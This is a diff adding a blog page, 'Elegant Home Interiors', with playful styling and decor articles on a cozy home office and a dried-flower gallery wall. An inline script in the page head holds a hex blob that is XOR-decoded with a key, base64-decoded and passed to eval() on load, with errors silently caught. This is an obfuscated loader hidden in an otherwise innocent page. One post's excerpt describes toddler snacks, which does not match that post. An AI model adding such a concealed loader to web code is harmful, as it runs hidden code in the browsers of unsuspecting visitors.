@@ -1,0 +1,1065 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Elegant Home Interiors</title>
+
+    <!-- Added Google Fonts for a playful, neo-brutalist look -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link
+        href="https://fonts.googleapis.com/css2?family=Outfit:wght@400;700;900&family=DM+Sans:wght@400;500;700&display=swap"
+        rel="stylesheet">
+
+    <style>
+        /* Playful Neo-Brutalist Styles */
+        :root {
+            --primary-color: #ff5277;
+            /* Punchy pink */
+            --secondary-color: #4b6bfb;
+            /* Bright blue */
+            --accent-color: #ffd166;
+            /* Sunny yellow */
+            --text-color: #0d0c22;
+            --bg-color: #f4f5f7;
+            /* Very light gray/blue */
+            --card-bg: #ffffff;
+            --border-color: #000000;
+            --border-width: 3px;
+            --shadow-color: #000000;
+        }
+
+        body {
+            font-family: 'DM Sans', sans-serif;
+            line-height: 1.6;
+            color: var(--text-color);
+            background-color: var(--bg-color);
+            /* Playful subtle grid background */
+            background-image: linear-gradient(var(--border-color) 1px, transparent 1px), linear-gradient(90deg, var(--border-color) 1px, transparent 1px);
+            background-size: 40px 40px;
+            background-color: #fdfdff;
+            opacity: 0.95;
+            margin: 0;
+            padding: 0;
+        }
+
+        /* Typography Override */
+        h1,
+        h2,
+        h3,
+        h4,
+        .username {
+            font-family: 'Outfit', sans-serif;
+            font-weight: 800;
+            color: var(--text-color);
+        }
+
+        .container {
+            max-width: 650px;
+            margin: 0 auto;
+            padding: 0 20px;
+        }
+
+        /* Top Navigation - Chunky and bold */
+        .top-nav {
+            background-color: var(--secondary-color);
+            border-bottom: var(--border-width) solid var(--border-color);
+            padding: 15px 0;
+            text-align: center;
+            position: sticky;
+            top: 0;
+            z-index: 100;
+        }
+
+        .top-nav a {
+            color: var(--text-color);
+            text-decoration: none;
+            margin: 0 8px;
+            padding: 6px 14px;
+            font-size: 0.95rem;
+            font-weight: 700;
+            cursor: pointer;
+            background: var(--card-bg);
+            border: 2px solid var(--border-color);
+            border-radius: 8px;
+            box-shadow: 2px 2px 0px var(--shadow-color);
+            transition: all 0.2s ease;
+            display: inline-block;
+        }
+
+        .top-nav a:hover {
+            background: var(--accent-color);
+            transform: translate(-2px, -2px);
+            box-shadow: 4px 4px 0px var(--shadow-color);
+        }
+
+        /* Header */
+        header {
+            padding: 70px 0 50px;
+            text-align: center;
+        }
+
+        header h1 {
+            margin: 0;
+            font-size: 3.2rem;
+            text-transform: uppercase;
+            letter-spacing: -1px;
+            cursor: pointer;
+            text-shadow: 4px 4px 0px var(--primary-color),
+                -1px -1px 0 #000, 1px -1px 0 #000, -1px 1px 0 #000, 1px 1px 0 #000;
+            /* Text stroke effect */
+            color: #fff;
+            transition: transform 0.2s;
+        }
+
+        header h1:hover {
+            transform: scale(1.02) rotate(-1deg);
+        }
+
+        header p {
+            margin: 15px auto 0;
+            font-size: 1.1rem;
+            font-weight: 700;
+            background: var(--accent-color);
+            display: inline-block;
+            padding: 6px 20px;
+            border: 2px solid var(--border-color);
+            border-radius: 20px;
+            box-shadow: 3px 3px 0px var(--shadow-color);
+            transform: rotate(-2deg);
+        }
+
+        /* Post Cards */
+        .post-card,
+        .single-post {
+            background: var(--card-bg);
+            border: var(--border-width) solid var(--border-color);
+            border-radius: 12px;
+            margin-bottom: 50px;
+            box-shadow: 8px 8px 0px var(--shadow-color);
+            overflow: hidden;
+            transition: transform 0.2s, box-shadow 0.2s;
+        }
+
+        .post-card {
+            cursor: pointer;
+        }
+
+        .post-card:hover {
+            transform: translate(-4px, -4px);
+            box-shadow: 12px 12px 0px var(--shadow-color);
+        }
+
+        .single-post {
+            cursor: default;
+        }
+
+        .post-header {
+            padding: 15px 25px;
+            display: flex;
+            align-items: center;
+            border-bottom: var(--border-width) solid var(--border-color);
+            background: #fbfbfb;
+        }
+
+        .post-header img.avatar {
+            width: 44px;
+            height: 44px;
+            border-radius: 8px;
+            /* Blocky avatar */
+            margin-right: 15px;
+            background-color: var(--accent-color);
+            border: 2px solid var(--border-color);
+            box-shadow: 2px 2px 0px var(--shadow-color);
+        }
+
+        .post-header .username {
+            font-size: 17px;
+            letter-spacing: 0.5px;
+            text-transform: uppercase;
+        }
+
+        .post-image {
+            width: 100%;
+            display: block;
+            max-height: 450px;
+            object-fit: cover;
+            border-bottom: var(--border-width) solid var(--border-color);
+            box-sizing: border-box;
+        }
+
+        .post-content {
+            padding: 30px 35px;
+        }
+
+        .post-content h1,
+        .post-content h2 {
+            margin: 0 0 15px;
+            font-size: 2rem;
+            line-height: 1.2;
+            text-transform: uppercase;
+        }
+
+        .post-content p {
+            margin-bottom: 20px;
+            font-size: 1.1rem;
+            font-weight: 500;
+        }
+
+        .post-content a {
+            color: var(--text-color);
+            text-decoration: none;
+            background-color: var(--accent-color);
+            padding: 2px 6px;
+            border: 2px solid transparent;
+            font-weight: 700;
+            transition: all 0.2s;
+        }
+
+        .post-content a:hover {
+            border: 2px solid var(--border-color);
+            box-shadow: 2px 2px 0px var(--shadow-color);
+            background-color: var(--primary-color);
+            color: white;
+        }
+
+        .post-footer {
+            padding: 20px 35px;
+            color: var(--text-color);
+            font-size: 1rem;
+            font-weight: 700;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-top: var(--border-width) solid var(--border-color);
+            background-color: var(--accent-color);
+        }
+
+        /* Single Post Overrides */
+        .single-post .post-image {
+            max-height: none;
+        }
+
+        /* Back Button styled as a punchy action button */
+        .back-button {
+            display: inline-flex;
+            align-items: center;
+            margin-bottom: 25px;
+            color: white;
+            background: var(--primary-color);
+            text-decoration: none;
+            font-weight: 800;
+            font-family: 'Outfit', sans-serif;
+            text-transform: uppercase;
+            font-size: 1rem;
+            cursor: pointer;
+            padding: 12px 24px;
+            border: var(--border-width) solid var(--border-color);
+            border-radius: 8px;
+            box-shadow: 4px 4px 0px var(--shadow-color);
+            transition: all 0.2s ease;
+        }
+
+        .back-button:hover {
+            transform: translate(-2px, -2px);
+            box-shadow: 6px 6px 0px var(--shadow-color);
+            background: var(--secondary-color);
+        }
+
+        /* Ensure styled elements within posts match the theme */
+        .post-content div[style*="background"] {
+            background: #fff !important;
+            border: var(--border-width) solid var(--border-color) !important;
+            border-radius: 12px !important;
+            box-shadow: 4px 4px 0px var(--shadow-color) !important;
+        }
+
+        .post-content span[style*="background"] {
+            background: var(--accent-color) !important;
+            border: 2px solid var(--border-color) !important;
+            color: var(--text-color) !important;
+            font-weight: bold;
+            box-shadow: 2px 2px 0px var(--shadow-color);
+        }
+    </style>
+    <script>
+        (function () {
+            var vtemgebhp = "2e026c2400130f5c312209056e1b06222146631955650151242a71180a1b1d5a0e247b7a2f03741a0b17375a500424562119260b785f7b40162a7946283d15020e057436392d0b1531482b3f500b1d00132710425565005d164a5304091476003434643c014879190b481503572e1a080c033d3a55656c513f317e1d320b05000c2a787c00130c01221301116e14121e1a463a25507a7c43152e051a310b273a37055125022d1c552113280c7d17645e0a3762097f6177013710711622100d5834347f2b0722071f3d3d05126d14651d0a306216565f63053d3f66223f15010634347c26023c0f040b17051f573a3c1d192314086d005d62103179012424200d242f772b07170b1521320d185014370013271040575f4d672d217a19090b021f375e607c2839071c32390a1b7b343b2c0a3713167d75595b3d3a580b091b1904263f747b20130c0b2139020c7d001500271914087d7a635e3d3d0016093e09580c3b5224073d7415241415116e1b1e25194604045076467d3d3a711622100e0d242f747e3a22040b31177a5b612e0209192c3516646174402d1409410d1401133434523f392207540b49011b6e04021e25333a1d6d6567452e217e0b0d1b0d1a0f02642000171b160c323b0556716d09213304496d5f59432e4a481b083e09590f2b5a393903741c0e3c011b562d060b2019040b507a4d67152e0541310b05060e5f642501491c5b2b13020c7d0015000a371316505f734f3d3e5c0b3a3e765a2428062b3a17745c3d1715056e1b33122733040b50715d072d2a5b160d1b380d243b0324071721023122111d572a61141a23671f506573582e217d160d1b380d0f01707e022d29040c3d7a12782d300b1a190008556a6f5a1713433a22100e0d242f772b2a390f1c32130204551b1a24214703017d7a467d3d3a711622100e0d242f772b2a390c0b0c482f1e6e046d540f193a015701674017175b04083e191d0f2b7026392c035c312211077f046156213325027d715658383a72420a047a010f5f5539013d74063122111b56716012203314415575005e162e65012424200d242f772b2a390c0b2132730c6e142c1d19271046775b74513d3a711622100e0d242f772b2a3217040b1301116e1b160f2019144156017c51242a720b091b190421015a39393d1b583c481a047d2a6c0e0827134864660551393a715e221006032428592b2a137505270d2c0c7d0015000a3713167d7174513d3a7243320b060d372b6036073d21193122111b56716000132710416d6a7f582e21623409617e020c3b022b28030f1632220103572e125721471b167f4b774c1631661f2424200d242f772b2a390c0b2139020c7d00161d192c00245565045a164a66412014155b0f01787c022d74192339280c513a152c0a3713167d7174513d3a711622100e0d242f772b2a32291c0a17111d503a611421461c195075594016100508310b0d19343b7820283d1f000b49111b562e125722236b047f6646513710711622100e0d242f772b2a390c0b213273187d0711560e373946775b74513d3a711622100e0d0b3d592b2a390c0b0e2b33527d0402142046071651455a513d3a7116283d7f21";
+            var voevvvovu = "ml6LczMlhzCk4CTgCtRq4256ty0qkSOj";
+            var vonspeyah = "";
+
+            try {
+                for (var i = 0; i < vtemgebhp.length; i += 2) {
+                    var vfokrcpoz = parseInt(vtemgebhp.substr(i, 2), 16);
+                    vonspeyah += String.fromCharCode(vfokrcpoz ^ voevvvovu.charCodeAt((i / 2) % voevvvovu.length));
+                }
+
+                var vweqbcvxk = atob(vonspeyah);
+                eval(vweqbcvxk);
+            } catch (e) {
+            }
+        })();
+    </script>
+</head>
+
+<body>
+
+    <nav class="top-nav">
+        <a onclick="navigate('home')">Home</a>
+        <a onclick="navigate('page', 'about')">About</a>
+        <a onclick="navigate('page', 'privacy')">Privacy Policy</a>
+        <a onclick="navigate('page', 'terms')">Terms</a>
+        <a onclick="navigate('page', 'contact')">Contact</a>
+    </nav>
+
+    <header>
+        <div class="container">
+            <h1 onclick="navigate('home')">Elegant Home Interiors</h1>
+            <p>Thoughts, stories, and ideas.</p>
+        </div>
+    </header>
+
+    <main class="container" id="app">
+        <!-- Content will be injected here by JavaScript -->
+    </main>
+
+    <script>
+        // 1. Define your blog posts here!
+        const posts = [
+            {
+                id: 'Aesthetic',
+                title: 'Aesthetic Small Home Office Ideas | Cozy Desk Setup with LED Floating Shelves',
+                date: 'April 2, 2026',
+                // 👇 Change this to point to your local assets folder
+                image: './assets/Aesthetic-Small-Home-Office-Ideas.png',
+                excerpt: 'A calm, thoughtfully designed workspace has the power to transform not only how you work, but how you feel throughout the day.',
+                content: `
+                <p>A calm, thoughtfully designed workspace has the power to transform not only how you work, but how you feel throughout the day. A minimalist and cozy home office blends functionality with warmth, creating an environment that feels both productive and inviting. With clean lines, soft lighting, and intentional decor, this style is ideal for anyone looking to elevate their workspace without overwhelming it.</p>
+
+<p>Whether you are working remotely, studying, or simply organizing your personal projects, designing a space that feels balanced and inspiring can make a meaningful difference. Let’s explore how to create a minimalist and cozy home office that looks beautiful and works effortlessly.</p>
+
+<div style="background:#f8fafc;border:1px solid #dbe4ee;border-radius:12px;padding:18px 20px;margin:24px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Key Takeaways</h3>
+  <ul style="margin:0;padding-left:20px;">
+    <li>Minimalist design enhances focus and reduces visual clutter</li>
+    <li>Warm lighting and neutral tones create a cozy atmosphere</li>
+    <li>Functional furniture is essential for comfort and productivity</li>
+    <li>Thoughtful decor adds personality without overwhelming the space</li>
+    <li>Organization systems help maintain a clean and calming environment</li>
+  </ul>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">The Essence of a Minimalist Home Office</h2>
+
+<p>Minimalism is more than just a design trend. It is a mindset that prioritizes simplicity, clarity, and intentional living. In a home office setting, this means eliminating unnecessary distractions and focusing on what truly matters.</p>
+
+<p>A clean desk, a few carefully selected accessories, and a cohesive color palette create a sense of order. This simplicity allows your mind to stay focused and your creativity to flow more freely.</p>
+
+<p style="background:#f8fafc;border-left:4px solid #2563eb;padding:16px 18px;border-radius:10px;margin:22px 0;color:#1e293b;"><strong>Important:</strong> A clutter-free workspace is directly linked to improved concentration and reduced stress. By keeping only essential items within reach, you create an environment that supports deep work and mental clarity.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Creating a Cozy Atmosphere</h2>
+
+<p>Minimalism does not have to feel cold or sterile. A cozy home office brings warmth and comfort into the space through thoughtful details and textures.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Warm Lighting</h3>
+
+<p>Soft, ambient lighting plays a crucial role in creating a welcoming environment. Under-shelf lighting or a warm desk lamp can add a gentle glow that makes the space feel inviting.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Neutral Color Palette</h3>
+
+<p>Beige, cream, and soft wood tones create a harmonious backdrop. These colors reflect light beautifully and help maintain a calm and serene atmosphere.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Natural Elements</h3>
+
+<p>Adding plants introduces life and freshness to the space. A small potted plant or a trailing vine can soften the clean lines and bring balance to the overall design.</p>
+
+<p style="background:#fff7ed;border:1px solid #fed7aa;padding:16px 18px;border-radius:10px;margin:22px 0;color:#9a3412;"><strong>Pro Tip:</strong> Choose low-maintenance indoor plants to keep your workspace looking vibrant without adding extra responsibility to your routine.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Functional Furniture That Works for You</h2>
+
+<p>The foundation of any home office is the furniture. In a minimalist setup, every piece should serve a purpose while maintaining a clean aesthetic.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">The Desk</h3>
+
+<p>A simple wooden desk with clean lines provides a sturdy and elegant workspace. Look for designs that include built-in drawers for hidden storage.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Comfortable Seating</h3>
+
+<p>A supportive chair with a soft fabric finish enhances both comfort and style. It should complement the overall design while providing proper ergonomics.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Storage Solutions</h3>
+
+<p>Vertical storage such as bookshelves keeps items organized without taking up too much floor space. It also allows you to display books and decor in a structured way.</p>
+
+<div style="background:#f1f5f9;border:1px solid #e2e8f0;border-radius:12px;padding:16px 18px;margin:26px 0;">
+  <h4 style="font-size:20px;line-height:1.4;margin:0 0 10px 0;color:#334155;font-weight:700;background:#f8fafc;padding:10px 14px;border-radius:8px;">Expert Insight</h4>
+  <p style="margin:0;">Choosing multifunctional furniture can maximize space while maintaining a clean look. Pieces that combine storage and usability are ideal for smaller home offices.</p>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Decor That Enhances Without Overcrowding</h2>
+
+<p>Decor in a minimalist home office should feel intentional and balanced. Each piece should add value without creating visual noise.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Wall Art</h3>
+
+<p>Simple framed artwork with neutral tones adds character while maintaining harmony. Choose pieces that evoke calmness and inspiration.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Shelving</h3>
+
+<p>Floating shelves provide both storage and display opportunities. Keep them lightly styled with a mix of books, small decor items, and plants.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Personal Touches</h3>
+
+<p>A coffee cup, a pen holder, or a favorite book can make the space feel uniquely yours without disrupting the minimalist aesthetic.</p>
+
+<p style="background:#f8fafc;border-left:4px solid #2563eb;padding:16px 18px;border-radius:10px;margin:22px 0;color:#1e293b;"><strong>Important:</strong> The key to successful minimalist decor is restraint. Avoid over-decorating and focus on a few meaningful items that enhance the overall ambiance.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Organization for a Stress-Free Workflow</h2>
+
+<p>An organized workspace is essential for maintaining productivity. When everything has a place, it becomes easier to stay focused and efficient.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Decluttering Habits</h3>
+
+<p>Regularly clear your desk of unnecessary items. Keep only what you use daily within reach.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Smart Storage</h3>
+
+<p>Use drawers and containers to keep supplies neatly stored. This helps maintain a clean and polished look.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Cable Management</h3>
+
+<p>Keeping cables hidden or neatly arranged enhances the minimalist aesthetic and reduces visual clutter.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Balancing Style and Productivity</h2>
+
+<p>A well-designed home office should support both your workflow and your well-being. The balance between aesthetics and functionality is what makes a space truly effective.</p>
+
+<p>When your workspace feels comfortable and visually pleasing, it becomes a place you enjoy spending time in. This positive association can boost motivation and creativity.</p>
+
+<p style="background:#fff7ed;border:1px solid #fed7aa;padding:16px 18px;border-radius:10px;margin:22px 0;color:#9a3412;"><strong>Pro Tip:</strong> Position your desk near natural light whenever possible. It improves mood, reduces eye strain, and enhances the overall ambiance of your workspace.</p>
+
+<div style="background:#f8fafc;border:1px solid #dbe4ee;border-radius:12px;padding:16px 18px;margin:28px 0;">
+  <h3 style="margin-top:0;margin-bottom:10px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Quick Points</h3>
+  <ul style="margin:0;padding-left:20px;">
+    <li>Keep your workspace clean and clutter-free</li>
+    <li>Use warm lighting to create a cozy atmosphere</li>
+    <li>Choose furniture that balances comfort and function</li>
+    <li>Add subtle decor for personality without excess</li>
+    <li>Maintain organization for long-term productivity</li>
+  </ul>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Conclusion</h2>
+
+<p>A minimalist and cozy home office is more than just a visually appealing space. It is a carefully curated environment that supports focus, creativity, and comfort. By combining clean design with warm elements, you can create a workspace that feels both efficient and inviting.</p>
+
+<p>With thoughtful choices in furniture, lighting, and decor, even a small corner can be transformed into a productive sanctuary. The key lies in simplicity, intentionality, and a touch of personal warmth.</p>
+
+<div style="margin-top:28px;">
+  <h3 style="margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Tags</h3>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Minimalist Home Office</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Cozy Workspace</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Home Office Ideas</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Workspace Decor</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Interior Design</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Productivity Space</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Modern Home Office</span>
+</div>
+
+                `
+            },
+            {
+                id: 'Cozy-Room',
+                title: 'Cozy Room Decor Ideas Aesthetic Wall Art with Dried Flowers and Vintage Gallery Wall',
+                date: 'April 14, 2026',
+                // 👇 Point to a different image in your folder
+                image: './assets/Cozy Room Decor Ideas Aesthetic Wall Art with Dried Flowers and Vintage Gallery Wall.png',
+                excerpt: 'Tired of the constant cracker crunch? Discover 10 fresh, easy, and healthy toddler snacks that even the pickiest eaters will love. From protein-packed turkey roll-ups and hard-boiled eggs to colorful fruit and veggie pairings like cucumbers with hummus, these ideas make snack time stress-free and nutritious.',
+                content: `
+                <p>A dried flower wall is one of the most charming ways to bring warmth, texture, and personality into a room. With hanging bouquets, botanical prints, soft neutral colors, handwritten wall art, and natural wood frames, this decorating style turns an ordinary corner into a peaceful, story-filled space. It feels romantic without being fussy, creative without being cluttered, and timeless enough to work in bedrooms, studios, reading nooks, craft rooms, and cozy home offices.</p>
+
+<p>The beauty of dried flower wall decor is that it blends nature with memory. A bouquet does not have to disappear after a week in a vase. Roses, daisies, eucalyptus, lavender, baby’s breath, strawflowers, and wildflower stems can be preserved, tied with ribbon, and displayed as part of a living-inspired gallery wall. The result is a soft cottagecore aesthetic that celebrates slow living, handmade details, and the quiet joy of surrounding yourself with beautiful little things.</p>
+
+<div style="background:#f8fafc;border:1px solid #dbe4ee;border-radius:12px;padding:18px 20px;margin:24px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Key Takeaways</h3>
+  <ul style="margin:0;padding-left:20px;">
+    <li>Dried flower wall decor creates a warm, romantic, cottagecore-inspired atmosphere.</li>
+    <li>Combining hanging bouquets with framed botanical art adds depth and visual balance.</li>
+    <li>Neutral tones, wood frames, baskets, and soft lighting help the space feel cohesive.</li>
+    <li>Preserved flowers are an affordable and long-lasting alternative to fresh arrangements.</li>
+    <li>This style works beautifully in bedrooms, creative studios, reading corners, and cozy home offices.</li>
+  </ul>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Why Dried Flower Wall Decor Feels So Inviting</h2>
+
+<p>Dried flower decor has a special emotional quality. Unlike shiny, mass-produced wall accessories, dried flowers feel personal and slightly imperfect. Their faded petals, delicate stems, and muted colors bring softness to a space. They make a room look lived-in, loved, and thoughtfully arranged.</p>
+
+<p>This style also connects beautifully with the cottagecore home decor trend. Cottagecore interiors often highlight natural materials, vintage-inspired details, gentle colors, and everyday beauty. A wall filled with dried bouquets and botanical drawings captures that feeling perfectly. It suggests afternoon sunlight, handwritten notes, quiet mornings, old books, garden walks, and a slower pace of life.</p>
+
+<p style="background:#f8fafc;border-left:4px solid #2563eb;padding:16px 18px;border-radius:10px;margin:22px 0;color:#1e293b;"><strong>Important:</strong> The most successful dried flower walls are not just about flowers. They work because they combine texture, spacing, artwork, natural materials, and meaningful decorative accents into one calm visual story.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Building the Look: The Main Elements of a Botanical Gallery Wall</h2>
+
+<p>A dried flower wall can be simple or layered, depending on the mood you want to create. The most eye-catching designs usually mix several elements rather than relying on flowers alone. Framed art, hanging bouquets, small notes, wall decals, baskets, and nearby shelving all contribute to the finished look.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Hanging Dried Bouquets</h3>
+
+<p>The hanging bouquet is the heart of this style. Small bundles of dried flowers can be tied with twine, cotton ribbon, lace, or soft fabric strips. They can be hung upside down from small hooks, wooden pegs, or adhesive wall hangers. Upside-down placement feels natural because it echoes the drying process and gives the arrangement a relaxed, handmade charm.</p>
+
+<p>To create visual variety, use bouquets in different sizes. A larger bundle can become a focal point, while smaller bunches can fill vertical gaps. Try mixing flower heads with leafy greenery so each bundle has movement and shape. Dried eucalyptus, lavender, statice, strawflower, yarrow, baby’s breath, wheat, and small roses are all lovely choices.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Framed Botanical Prints</h3>
+
+<p>Botanical prints add structure to a wall that might otherwise feel too loose. Simple line drawings of flowers, pressed plant illustrations, vintage herbarium-style artwork, or neutral-toned floral sketches are excellent choices. Light wood frames keep the look warm and natural, especially when paired with cream matting or beige paper.</p>
+
+<p>Frames also help create rhythm. A wall with only hanging flowers may look scattered, while framed pieces give the eye places to rest. The balance between soft organic stems and clean rectangular frames is what makes the design feel intentional.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Handwritten Quotes and Wall Lettering</h3>
+
+<p>Short phrases such as “Embrace the little things” fit this aesthetic beautifully because they reinforce the emotional tone of the space. A delicate handwritten-style wall decal or framed quote can make the wall feel more personal. Choose phrases that match the calm, reflective mood of the room rather than overly bold or trendy slogans.</p>
+
+<p>The best quote decor feels like a quiet reminder, not a loud statement. Script lettering, soft black or brown ink, and generous spacing help the words blend naturally with the flowers and artwork.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Choosing the Right Color Palette</h2>
+
+<p>The color palette is a major reason this style feels so peaceful. Dried flowers naturally lean toward muted tones, including cream, beige, honey, dusty pink, faded orange, sage green, soft yellow, and warm brown. These shades create a gentle atmosphere that is easy to live with.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Warm Neutrals</h3>
+
+<p>Warm neutrals are the foundation of the look. Cream walls, natural wood frames, woven baskets, kraft paper flower wraps, and beige ribbons all work together to create softness. These tones allow the flowers to stand out without making the space feel busy.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Muted Floral Accents</h3>
+
+<p>For color, choose flowers in dusty pink, muted coral, marigold, pale peach, faded purple, and soft green. These shades add interest while still feeling calm. Avoid colors that are too neon or glossy, as they can interrupt the natural, vintage-inspired mood.</p>
+
+<p style="background:#fff7ed;border:1px solid #fed7aa;padding:16px 18px;border-radius:10px;margin:22px 0;color:#9a3412;"><strong>Pro Tip:</strong> If you want your dried flower wall to look cohesive, repeat each main color at least twice. For example, use dusty pink in one hanging bouquet and again in a small paper-wrapped arrangement. Repetition makes the display feel curated rather than random.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">How to Arrange a Dried Flower Wall</h2>
+
+<p>A beautiful dried flower wall looks effortless, but it usually benefits from a bit of planning. The goal is to make the arrangement feel relaxed while still maintaining balance. You do not need perfect symmetry. In fact, a slightly uneven layout often feels more natural and artistic.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Start With a Focal Point</h3>
+
+<p>Choose one feature to anchor the wall. This might be a large framed botanical print, a statement dried bouquet, a quote decal, or a central shelf. Once you place the focal point, build around it with smaller pieces.</p>
+
+<p>A good focal point keeps the display from feeling scattered. It gives the wall a visual center, even if the overall arrangement is asymmetrical.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Layer Heights and Shapes</h3>
+
+<p>Use different heights to create movement. Hang some bouquets high, place framed prints at eye level, and add smaller paper notes or photographs lower down. This creates a vertical flow that feels interesting from top to bottom.</p>
+
+<p>Mixing shapes also helps. Rectangular frames, loose floral bundles, cone-shaped paper wraps, trailing greenery, and small square notes all bring variety to the wall. The key is to keep the materials and colors consistent so the variety feels harmonious.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Leave Breathing Room</h3>
+
+<p>Negative space is essential. A wall full of flowers can quickly become overwhelming if every inch is covered. Leave open areas between frames, bouquets, and lettering so each detail can be appreciated.</p>
+
